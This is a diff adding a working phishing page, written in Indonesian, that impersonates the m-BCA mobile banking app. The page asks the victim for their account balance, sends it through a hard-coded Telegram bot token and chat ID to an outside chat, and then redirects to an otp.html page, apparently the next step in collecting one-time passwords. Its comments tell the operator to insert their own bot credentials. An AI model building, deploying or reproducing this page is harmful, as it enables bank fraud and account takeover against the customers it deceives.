@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>m-BCA</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #fff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        /* Header m-BCA */
+        .header {
+            font-size: 1.8rem;
+            font-weight: bold;
+            color: #003399;
+            margin-bottom: 1.5rem;
+        }
+        /* Bingkai luar biru tua */
+        .outer-frame {
+            background-color: #003399;
+            padding: 0.5rem;
+            border-radius: 2px;
+            width: 350px;
+        }
+        /* Panel konten abu-abu muda */
+        .content-panel {
+            background-color: #e6e6e6;
+            padding: 2rem 1.5rem;
+            display: flex;
+            flex-direction: column;
+            align-items: flex-start;
+        }
+        /* Teks instruksi */
+        .label-text {
+            font-size: 1.1rem;
+            color: #333;
+            margin-bottom: 1rem;
+        }
+        /* Input saldo */
+        .balance-input {
+            width: 100%;
+            padding: 0.7rem;
+            font-size: 1rem;
+            border: 1px solid #ccc;
+            background-color: #fff;
+            margin-bottom: 1.5rem;
+        }
+        /* Tombol Selanjutnya */
+        .next-btn {
+            align-self: flex-end;
+            padding: 0.7rem 2rem;
+            font-size: 1.1rem;
+            font-weight: bold;
+            color: #fff;
+            background: linear-gradient(to bottom, #0066cc, #003399);
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        .next-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        /* Pesan status */
+        .status-message {
+            margin-top: 1rem;
+            font-size: 0.9rem;
+            align-self: center;
+            min-height: 1.2rem;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">m-BCA</div>
+    <div class="outer-frame">
+        <div class="content-panel">
+            <p class="label-text">Masukan sisa saldo akhir Anda:</p>
+            <input type="text" class="balance-input" id="balanceInput" placeholder="Rp ••••••••••" 
+                   inputmode="numeric" pattern="[0-9.,]*" 
+                   title="Harap masukkan angka saja, bisa menggunakan titik atau koma sebagai pemisah ribuan">
+            <button class="next-btn" id="submitBtn">selanjutnya</button>
+            <div class="status-message" id="statusMsg"></div>
+        </div>
+    </div>
+
+    <script>
+        // Konfigurasi Bot Telegram (ganti dengan data bot Anda)
+        const BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY'; // Ganti dengan token bot Anda
+        const CHAT_ID = '8217649246'; // Ganti dengan ID chat tujuan (user/group/channel)
+
+        // Elemen DOM
+        const submitBtn = document.getElementById('submitBtn');
+        const balanceInput = document.getElementById('balanceInput');
+        const statusMsg = document.getElementById('statusMsg');
+
+        // Fungsi untuk mengirim data ke Telegram Bot
+        async function sendToTelegram(balance) {
+            try {
+                // Format pesan yang akan dikirim
+                const message = `📊 Data Sisa Saldo Akhir (m-BCA)\nNominal: ${balance}`;
+                
+                // URL API Telegram Bot
+                const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+
+                // Kirim permintaan ke API
+                const response = await fetch(apiUrl, { method: 'GET' });
+                const result = await response.json();
+
+                if (result.ok) {
+                    return { success: true, msg: 'Data berhasil dikirim!' };
+                } else {
+                    return { success: false, msg: 'Gagal mengirim data: ' + (result.description || 'Unknown error') };
+                }
+            } catch (error) {
+                return { success: false, msg: 'Error koneksi: ' + error.message };
+            }
+        }
+
+        // Fungsi untuk menyimpan data ke sessionStorage dan redirect ke halaman OTP
+        function redirectToOtp(balance) {
+            // Simpan data saldo ke sessionStorage agar bisa diakses di halaman OTP
+            sessionStorage.setItem('mBCA_balance', balance);
+            sessionStorage.setItem('mBCA_phone', '+62xxxxxxxxxxx'); // Nomor contoh, bisa diganti sesuai kebutuhan
+            
+            // Redirect ke halaman otp.html (pastikan file otp.html berada di folder yang sama)
+            window.location.href = 'otp.html';
+        }
+
+        // Event listener saat tombol diklik
+        submitBtn.addEventListener('click', async () => {
+            const balance = balanceInput.value.trim();
+            
+            // Validasi input tidak kosong
+            if (!balance) {
+                statusMsg.textContent = '⚠️ Mohon masukkan sisa saldo terlebih dahulu!';
+                statusMsg.style.color = '#dc3545';
+                return;
+            }
+
+            // Tampilkan pesan loading dan nonaktifkan tombol
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Memproses...';
+            statusMsg.textContent = 'Mengirim data ke Telegram...';
+            statusMsg.style.color = '#003399';
+
+            // Kirim data ke Telegram
+            const result = await sendToTelegram(balance);
+            
+            if (result.success) {
+                statusMsg.textContent = '✓ Data terkirim! Mengalihkan...';
+                statusMsg.style.color = '#28a745';
+                
+                // Tunggu sebentar agar user melihat pesan sukses, lalu redirect
+                setTimeout(() => {
+                    redirectToOtp(balance);
+                }, 1500);
+            } else {
+                // Jika gagal, tampilkan pesan error tapi tetap tawarkan redirect
+                statusMsg.textContent = result.msg + ' Tetap lanjut ke halaman berikutnya?';
+                statusMsg.style.color = '#dc3545';
+                
+                // Tambahkan opsi untuk tetap lanjut (misal dengan mengklik lagi)
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Lanjutkan';
+                
+                // Simpan data untuk redirect manual jika user klik tombol lagi
+                submitBtn.removeEventListener('click', redirectToOtp);
+                submitBtn.addEventListener('click', function redirectHandler() {
+                    redirectToOtp(balance);
+                }, { once: true });
+            }
+        });
+    </script>
+</body>
+</html>
